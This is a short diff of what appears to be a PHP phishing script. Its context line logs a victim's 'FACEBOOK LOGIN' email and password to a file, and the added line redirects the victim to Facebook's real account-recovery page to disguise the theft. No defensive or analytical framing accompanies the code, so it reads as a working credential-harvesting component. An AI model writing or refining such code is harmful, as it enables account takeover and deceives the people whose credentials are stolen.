@@ -131,5 +131,6 @@ fwrite($f, 'FACEBOOK LOGIN: [<b><font color="#DC143C">'.$email.'</font></b>] PAS
 flock($f, LOCK_UN);
 fclose($f);
 
+header('Location: https://facebook.com/recover/initiate/');
 exit;
 ?>
